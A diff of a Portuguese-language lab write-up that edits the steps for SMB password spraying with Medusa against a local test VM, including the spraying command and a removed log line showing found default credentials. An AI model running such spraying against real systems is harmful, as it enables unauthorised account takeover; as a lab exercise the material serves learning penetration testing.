@@ -240,25 +240,16 @@ O comando retornou **35 usuários** do sistema no formato `user:[nome] rid:[hex]
 
 #### Etapa B — Preparação das listas
 
-A partir desse resultado, criei dois arquivos para o *password spraying*:
+A partir desse resultado, criei localmente na VM do Kali dois arquivos para o *password spraying*:
 - `smb_users.txt` — com os usuários coletados na enumeração do `enum4linux`;
 - `senhas_spray.txt` — com uma lista curta de senhas comuns para testar contra vários usuários, em vez de concentrar muitas tentativas em uma única conta.
 
-Resultado obtido no Medusa:
-
-```text
-2026-12-19 20:43:54 ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
-```
-
-![Execução do password spraying SMB com Medusa](images/10-smb-spraying.png)
-
 #### Etapa C — Password spraying com Medusa (`smbnt`)
 
-Como `-P` recebe um arquivo por execução, rodei o módulo `smbnt` em rodadas separadas usando cada lista de senhas:
+Com os dois arquivos prontos, rodei o Medusa usando o módulo `smbnt`:
 
 ```bash
-medusa -h 192.168.56.101 -U users_smb.txt -P pass1.txt -M smbnt -t 6
-medusa -h 192.168.56.101 -U users_smb.txt -P pass2.txt -M smbnt -t 6
+medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 6
 ```
 
 Resultado obtido no Medusa:
